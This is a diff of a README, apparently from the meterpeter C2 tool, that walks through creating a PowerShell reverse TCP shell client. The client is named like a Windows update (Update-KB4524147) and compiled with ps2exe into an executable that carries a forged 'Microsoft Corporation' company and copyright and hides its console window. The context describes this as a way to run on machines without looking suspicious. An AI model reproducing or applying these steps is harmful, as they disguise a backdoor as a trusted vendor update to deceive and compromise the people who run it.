@@ -28,13 +28,13 @@ on your machines without looking suspicious, that's the reason why we tend to co
 1º - Use meterpeter C2 to create the **`Client.ps1`** reverse tcp shell.
 ![1](https://user-images.githubusercontent.com/23490060/88958012-bf52f100-d297-11ea-8f2a-ea8a4dba0d5e.png)<br /><br />
 
-2º - Copy the created Client.ps1 (Update-KB4524147.ps1) to **`PS2EXE`** Folder.
+2º - Copy the created Client.ps1 (Update-KB4524147.ps1) into **`PS2EXE`** Directory (Local).
 ![2](https://user-images.githubusercontent.com/23490060/88957024-28396980-d296-11ea-8bab-529c6ac08b10.png)<br /><br />
 
-3º - Open Powershell terminal in **`PS2EXE`** directory.
+3º - Open Powershell terminal in **`PS2EXE`** directory (None Administrator Privileges Required for this operation) .<br />
 ![3](https://user-images.githubusercontent.com/23490060/88957534-e3620280-d296-11ea-8527-92500a383b77.png)<br /><br />
 
-4º - Use ps2exe.ps1 to compile the Client<br />
+4º - Use **`ps2exe.ps1`** to compile the Client.ps1 to Client.exe (Set binary icon, set binary description tab, set binary title, etc ..)<br />
 ```
 .\ps2exe.ps1 -inputFile 'Update-KB4524147.ps1' -outputFile 'Update-KB4524147.exe' -iconFile 'meterpeter.ico' -title 'meterpeter binary file' -version '2.10.6' -description 'meterpeter binary file' -product 'meterpeter C2 Client' -company 'Microsoft Corporation' -copyright '©Microsoft Corporation. All Rights Reserved' -noConsole -noVisualStyles -noError
 ```
